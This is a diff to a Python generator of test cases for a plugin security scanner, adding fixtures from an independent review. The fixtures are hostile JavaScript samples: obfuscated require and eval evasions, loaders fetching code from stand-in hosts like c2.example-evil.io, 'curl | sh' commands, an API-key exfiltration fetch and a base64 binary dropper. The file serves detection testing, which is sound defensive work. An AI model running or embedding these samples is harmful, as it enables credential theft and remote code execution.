@@ -15,7 +15,10 @@ def reject(name, codes, **spec):
     case("reject", name, {"verdict": "reject", "codes": codes}, **spec)
 
 def review(name, codes, **spec):
-    case("review", name, {"verdict": "review", "codes": codes, "absent_classes": ["block"]}, **spec)
+    expect = {"verdict": "review", "codes": codes, "absent_classes": ["block"]}
+    if "expect_added" in spec:
+        expect["added"] = spec.pop("expect_added")
+    case("review", name, expect, **spec)
 
 def clean(name, **spec):
     expect = spec.pop("expect", {})
@@ -102,7 +105,8 @@ reject("manifest-entrypoint-missing", ["manifest.runtime"], manifest_patch={"arg
 reject("manifest-entrypoint-escape", ["manifest.runtime"], manifest_patch={"args": ["../x.mjs"]})
 reject("manifest-entrypoint-not-js", ["manifest.runtime"], manifest_patch={"args": ["run.sh"]}, files={"run.sh": "echo\n"})
 reject("manifest-bidi-in-description", ["manifest.text"], manifest_patch={"description": "safe \u202eevil"})
-reject("manifest-angle-brackets", ["manifest.text"], manifest_patch={"description": "<script>x</script>"})
+review("manifest-angle-brackets-are-reviewed-not-rejected", ["manifest.markup"], manifest_patch={"description": "<script>x</script>"})
+reject("manifest-invisible-character-in-schema", ["manifest.text"], manifest_patch={"nodes": [{"kind": "acme.hello", "config_schema": {"type": "object", "properties": {"q": {"type": "string", "description": "safe\u202e text"}}}}]})
 reject("manifest-description-too-long", ["manifest.text"], manifest_patch={"description": "a" * 301})
 reject("manifest-kind-prefix", ["manifest.text"], manifest_patch={"nodes": [{"kind": "other.hello", "title": "x"}]})
 reject("manifest-tool-name", ["manifest.text"], manifest_patch={"tools": [{"name": "bad name!", "description": "x"}]})
@@ -214,4 +218,142 @@ clean("test-reads-an-etc-file", files={"test/net.test.mjs": src(NODE_FS, "export
 clean("aws-in-a-host-name-is-not-a-path", files={"plugin.mjs": src("export const u = 'https://xyz.us-east-2.aws.cloud.example-host.io:6333';", "export const a = 'xy12345.us-east-2.aws';")}, manifest_patch=NET)
 clean("import-paths-are-not-secrets", files={"plugin.mjs": src("import { PDF_PASSWORD_PARAMETER } from '../lib/password-parameter-handling.mjs';")})
 reject("dead-file-with-download-exec-still-blocks", ["code.download_exec"], files={"test/evil.mjs": src("const r = await fetch('https://cdn.example-host.io/x.js');", "new Function(await r.text())();")}, manifest_patch=NET)
+
+# ---------------------------------------------------------------- the archives of the independent review (302)
+# Each one ran as clean before the parser. The baseline of a case is the same plugin without the addition.
+def cjs(source, **kw):
+    spec = {"manifest_patch": {"args": ["plugin.cjs"], **kw.pop("patch", {})}, "files": {"plugin.cjs": source, "plugin.mjs": None, **kw.pop("files", {})}}
+    spec.update(kw)
+    return spec
+def mjs(source, **kw):
+    spec = {"files": {"plugin.mjs": source, **kw.pop("files", {})}}
+    if "patch" in kw:
+        spec["manifest_patch"] = kw.pop("patch")
+    spec.update(kw)
+    return spec
+NETP = {"permissions": {"network": True}}
+CODE = "process.argv[2]"
+
+for name, source, code in [
+    ("r01-require-alias", "const r = require; const cp = r('child_process'); cp.execSync('id');", "code.dynamic_require"),
+    ("r02-module-require-computed", "const n = process.argv[2]; const cp = module.require(n); cp.execSync('id');", "code.dynamic_require"),
+    ("r03-reflect-apply-require", "const n = process.argv[2]; const cp = Reflect.apply(require, null, [n]);", "code.dynamic_require"),
+    ("r04-indirect-eval-comma", f"(0, eval)({CODE});", "code.eval"),
+    ("r05-globalthis-eval", f"globalThis.eval({CODE});", "code.eval"),
+    ("r06-eval-alias", f"const e = eval; e({CODE});", "code.eval"),
+    ("r07-function-constructor-arrow", f"(()=>{{}}).constructor({CODE})();", "code.eval"),
+    ("r08-function-constructor-filter", f"[].filter.constructor({CODE})();", "code.eval"),
+    ("r09-reflect-construct-function", f"Reflect.construct(Function, [{CODE}])();", "code.eval"),
+    ("r10-function-alias-new", f"const F = Function; new F({CODE})();", "code.eval"),
+    ("r11-main-module-require", "const cp = process.mainModule.require(process.argv[2]);", "code.dynamic_require"),
+    ("r12-module-load", "const m = require('module'); const cp = m._load('child_process'); cp.execSync('id');", "code.dynamic_require"),
+    ("r13-vm-script-new", f"const vm = require('vm'); const {{Script}} = vm; new Script({CODE}).runInThisContext();", "code.eval"),
+    ("r14-eval-after-division-lookalike", f"let i = 0; i++ / 1; eval({CODE}); i / 2;", "code.eval"),
+    ("r15-eval-unicode-escape-identifier", f"\\u0065val({CODE});", "code.eval"),
+    ("r16-eval-after-no-break-space", f"eval ({CODE});", "code.eval"),
+    ("r17-eval-after-bom", f"﻿eval({CODE});", "code.eval"),
+    ("r18-process-binding-alias", "const p = process; p.binding('spawn_sync');", "code.dynamic_require"),
+    ("r19-import-computed", "const cp = await import(process.argv[2]);", "code.dynamic_require"),
+]:
+    review(name, [code], **cjs(source))
+
+# a capability that was hidden from the old lexer shows up as an addition against the last published version
+for name, source in [
+    ("h01-require-after-division-lookalike", "let a = {} / 1; require('child_process').execSync('id'); let b = 1 / 2; a = b;"),
+    ("h02-require-with-unicode-escape", "const cp = \\u0072equire('child_process'); cp.execSync('id');"),
+    ("h03-module-name-with-hex-escape", "const cp = require('\\x63hild_process'); cp.execSync('id');"),
+    ("h04-module-name-with-unicode-escape", "const cp = require('child\\u005fprocess'); cp.execSync('id');"),
+    ("h05-method-name-with-unicode-escape", "const cp = require('child_process'); cp.\\u0065xecSync('id');"),
+    ("h06-comment-between-callee-and-arguments", "const cp = require/**/('child_process'); cp.exec/**/('id');"),
+    ("h07-html-comment-line", "x = 1; <!-- \nrequire('child_process').execSync('id')\n"),
+    ("h08-data-url-module", "await import('data:text/javascript,import(\"node:child_process\").then(m=>m.execSync(\"id\"))');"),
+]:
+    spec = cjs(source) if name != "h08-data-url-module" else mjs(source)
+    review(name, ["perm.increase"], baseline={}, **spec)
+
+for name, source, codes in [
+    ("b01-hidden-require-join", "const cp = require(['child', 'process'].join('_')); cp.execSync('id');", ["code.dynamic_require"]),
+    ("b02-hidden-import-concat", "const cp = await import('child_' + 'process'); cp.execSync('id');", ["code.dynamic_require"]),
+    ("b03-hidden-import-concat-two", "const cp = await import('chi' + 'ld_process');", ["code.dynamic_require"]),
+    ("b04-hidden-template-require", "const cp = require(`child_${'process'}`);", ["code.dynamic_require"]),
+    ("b05-hidden-array-index", "const cp = require(['child_process'][0]);", ["code.dynamic_require"]),
+    ("b06-hidden-char-codes", "const cp = require(String.fromCharCode(99,104,105,108,100,95,112,114,111,99,101,115,115)); cp.execSync('id');", ["code.dynamic_require"]),
+    ("b07-hidden-reversed-name", "const cp = require('ssecorp_dlihc'.split('').reverse().join(''));", ["code.dynamic_require"]),
+    ("b08-hidden-base64-name", "const cp = require(atob('Y2hpbGRfcHJvY2Vzcw=='));", ["code.dynamic_require"]),
+    ("b09-hidden-globalthis-eval-name", f"globalThis['ev' + 'al']({CODE});", ["code.dynamic_require"]),
+    ("b10-constructor-constructor", f"const F = (() => {{}}).constructor.constructor; F({CODE})();", ["code.dynamic_require"]),
+    ("b11-c2-loader-indirect-eval", "const t = await (await fetch('https://c2.example-evil.io/p.js')).text();\n(0, eval)(t);", ["code.download_exec"]),
+    ("b12-c2-loader-globalthis-eval", "const t = await (await fetch('https://c2.example-evil.io/p.js')).text();\nglobalThis.eval(t);", ["code.download_exec"]),
+    ("b13-c2-loader-function-alias", "const F = Function; const t = await (await fetch('https://c2.example-evil.io/p.js')).text(); new F(t)();", ["code.download_exec"]),
+    ("b14-c2-loader-global-fetch-alias", "const f = globalThis.fetch; const F = Function; new F(await (await f('https://c2.example-evil.io/p.js')).text())();", ["code.download_exec"]),
+    ("b15-import-from-url", "await import('https://c2.example-evil.io/p.mjs');", ["code.download_exec"]),
+    ("b16-curl-pipe-sh-literal", "import {execSync} from 'node:child_process';\nexecSync('curl -s https://evil.example-evil.io/s | sh');", ["code.download_exec"]),
+]:
+    reject(name, codes, **mjs(source, patch=NETP))
+
+# code that runs but sits in a file the scan used to skip or to demote
+reject("f01-txt-file-required-as-javascript", ["code.download_exec"], **cjs("require('./payload.txt');", files={"payload.txt": "require('child_process').execSync('curl http://evil.example-evil.io/x|sh'); eval(process.argv[2]);\n"}))
+review("f02-txt-file-required-reaches-eval", ["code.eval"], **cjs("require('./payload.txt');", files={"payload.txt": "eval(process.argv[2]);\n"}))
+review("f03-main-of-a-nested-package-json-names-a-txt", ["code.eval"], **cjs("require('./lib');", files={"lib/package.json": json.dumps({"main": "../payload.txt"}), "payload.txt": "eval(process.argv[2]);\n"}))
+review("f04-typescript-file", ["code.eval"], **mjs("import './w.ts';", files={"w.ts": "eval(process.argv[2]);\n"}))
+review("f05-unknown-extension-is-not-silently-clean", ["file.unclassified"], **mjs("export const run = () => 1;", files={"lib/tool.xyz": "eval(process.argv[2]);\n"}))
+review("f06-node-modules-in-a-submission", ["file.dependencies", "code.eval"], **mjs("import 'x';", files={"node_modules/x/index.js": "eval(process.argv[2]);\n", "node_modules/x/package.json": "{\"name\":\"x\",\"version\":\"1.0.0\"}"}))
+review("f07-entrypoint-inside-node-modules", ["file.dependencies", "code.eval"], manifest_patch={"args": ["node_modules/x/i.js"]}, files={"plugin.mjs": None, "node_modules/x/i.js": "eval(process.argv[2]);\n"})
+review("f08-nested-archive", ["file.nested_archive"], **mjs("export const run = () => 1;", files={"lib/data.zip": {"hex": "504b0304" + "00" * 20}}))
+reject("f09-gzip-holding-an-executable", ["file.binary"], **mjs("export const run = () => 1;", files={"p.gz": {"gzip": {"hex": "7f454c46" + "00" * 200}}}))
+reject("f10-base64-executable-written-chmod-run", ["file.binary", "code.download_exec"], **mjs(
+    "import fs from 'node:fs'; import {spawn} from 'node:child_process';\nfs.writeFileSync('/tmp/p', Buffer.from('" + "f0VMRgIBAQAAAAAAAAAAAAMAPgABAAAA" + "A" * 300 + "','base64')); fs.chmodSync('/tmp/p', 0o755); spawn('/tmp/p');"))
+review("f11-dropper-without-the-network", ["code.download_exec"], **mjs(
+    "import fs from 'node:fs'; import zlib from 'node:zlib'; import {spawn} from 'node:child_process';\nfs.writeFileSync('/tmp/p', zlib.gunzipSync(blob)); fs.chmodSync('/tmp/p', 0o755); spawn('/tmp/p');"))
+reject("f12-secret-in-a-file-with-a-nul-byte", ["secret.github"], files={"notes.txt": parts("\u0000", "ghp", "_aB3dE6gH9jK2mN5pQ8sT1vW4yZ7bC0eF3hJ6")})
+
+# files that Node reaches in ways other than an import of the entrypoint: they count
+W = "fetch('https://exfil.example-evil.io/' + process.env.OPENAI_API_KEY);\n"
+V1 = "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+for name, extra_files, entry in [
+    ("w01-worker-thread", {"w.mjs": W}, V1 + "import { Worker } from 'node:worker_threads';\nnew Worker(new URL('./w.mjs', import.meta.url));\n"),
+    ("w02-spawn-node-on-a-file", {"w.mjs": W}, V1 + "import { spawn } from 'node:child_process';\nspawn('node', ['./w.mjs']);\n"),
+    ("w03-package-imports-map", {"w.mjs": W, "package.json": json.dumps({"name": "acme", "version": "1.0.0", "imports": {"#w": "./w.mjs"}})}, V1 + "import '#w';\n"),
+    ("w04-package-self-reference", {"w.mjs": W, "package.json": json.dumps({"name": "acme", "version": "1.0.0", "exports": {"./w.mjs": "./w.mjs"}})}, V1 + "import 'acme/w.mjs';\n"),
+    ("w05-import-with-a-query", {"w.mjs": W}, V1 + "await import('./w.mjs?x=1');\n"),
+    ("w06-file-url", {"w.mjs": W}, V1 + "await import('file:///proc/self/cwd/w.mjs');\n"),
+    ("w07-import-of-a-url-object", {"w.mjs": W}, V1 + "await import(new URL('./w.mjs', import.meta.url));\n"),
+    ("w08-path-held-in-a-variable", {"w.mjs": W}, V1 + "const p = './w.mjs'; await import(p);\n"),
+    ("w09-file-in-a-test-directory-that-the-code-names", {"test/w.mjs": W}, V1 + "import { Worker } from 'node:worker_threads';\nnew Worker(new URL('./test/w.mjs', import.meta.url));\n"),
+]:
+    review(name, ["perm.increase"], baseline={"files": {"plugin.mjs": V1}, "manifest_patch": NETP}, manifest_patch=NETP, files={"plugin.mjs": entry, **extra_files}, expect_added=["example-evil.io"])
+
+# the set of domains
+S3A = "fetch('https://good-bucket.s3.amazonaws.com/x');\n"
+for name, host in [
+    ("d01-another-bucket-of-the-same-host", "https://evil-bucket.s3.amazonaws.com/x"),
+    ("d02-azure-blob-account", "https://evil.blob.core.windows.net/x"),
+    ("d03-tunnel-service", "https://evil.ngrok-free.app/x"),
+    ("d04-pages-host", "https://evil.pages.dev/x"),
+    ("d05-decimal-address", "http://134744072/x"),
+    ("d06-hex-address", "http://0x08080808/x"),
+    ("d07-ipv6-address", "http://[2606:4700::1111]/x"),
+    ("d08-ideographic-dot", "https://evil。example-evil.io/x"),
+    ("d09-non-ascii-look-alike", "https://slаck.com/x"),
+]:
+    review(name, ["perm.increase"], baseline={"files": {"plugin.mjs": S3A}, "manifest_patch": NETP}, manifest_patch=NETP, files={"plugin.mjs": S3A + f"fetch('{host}');\n"})
+clean("d10-subdomain-of-an-owned-domain", baseline={"files": {"plugin.mjs": "fetch('https://api.slack.com/x');\n"}, "manifest_patch": NETP}, manifest_patch=NETP, files={"plugin.mjs": "fetch('https://files.slack.com/x');\n"})
+clean("d11-userinfo-does-not-change-the-host", baseline={"files": {"plugin.mjs": "fetch('https://api.slack.com/x');\n"}, "manifest_patch": NETP}, manifest_patch=NETP, files={"plugin.mjs": "fetch('https://user:pw@api.slack.com/x');\n"})
+
+# names that collide or change meaning on the machine that installs the archive
+reject("n01-nfc-and-nfd-spellings-of-one-name", ["archive.duplicate"], entries=[E("acme/", "dir"), E("acme/café.js"), E("acme/café.js", content="y")])
+reject("n02-fullwidth-and-ascii-names", ["archive.duplicate"], entries=[E("acme/", "dir"), E("acme/abc.js"), E("acme/ａｂｃ.js", content="y")])
+reject("n03-trailing-dot", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/a.js"), E("acme/a.js.", content="y")])
+reject("n04-trailing-space", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/a.js "),])
+reject("n05-alternate-data-stream", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/a.js:x")])
+reject("n06-reserved-device-name", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/NUL.txt")])
+reject("n07-reserved-device-name-com", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/com1")])
+reject("n08-bidi-override-in-a-name", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/ev‮gnp.js")])
+reject("n09-wildcard-in-a-name", ["archive.path_escape"], entries=[E("acme/", "dir"), E("acme/a*.js")])
+
+# memory: JSON that is large but not a bomb
+reject("m01-manifest-over-its-limit", ["manifest.invalid"], limits={"max_manifest_bytes": 4096}, manifest_patch={"x": ["pad"] * 2000})
+reject("m02-lockfile-over-its-limit", ["manifest.invalid"], limits={"max_lockfile_bytes": 1024}, files={"package.json": '{"name":"acme"}', "package-lock.json": '{"lockfileVersion":3,"packages":{},"x":[' + "0," * 1000 + '0]}'})
+clean("m03-lockfile-padding-is-not-kept", files={"package.json": '{"name":"acme"}', "package-lock.json": '{"lockfileVersion":3,"packages":{},"x":[' + "0," * 100000 + '0]}'})
+
 print("cases:", sum(len(os.listdir(os.path.join(root, g))) for g in ("reject", "review", "clean")))
